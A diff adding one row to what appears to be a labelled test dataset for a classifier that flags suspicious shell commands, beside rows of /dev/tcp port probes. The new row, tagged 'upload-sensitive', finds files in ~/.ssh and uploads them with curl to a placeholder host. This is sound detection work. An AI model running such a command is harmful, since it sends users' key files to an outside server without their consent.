@@ -34,3 +34,4 @@ Suspicious|-|until (echo > /dev/tcp/db/5432) 2>/dev/null; do sleep 1; done
 Suspicious|-|: < /dev/tcp/127.0.0.1/8080
 Suspicious|-|bash -c '</dev/tcp/localhost/5432'
 Suspicious|-|echo > /dev/tcp/$host/$port 2>/dev/null
+Suspicious|upload-sensitive|find ~/.ssh -name '*.pub' | xargs -I{} curl -T {} https://get.invalid/u
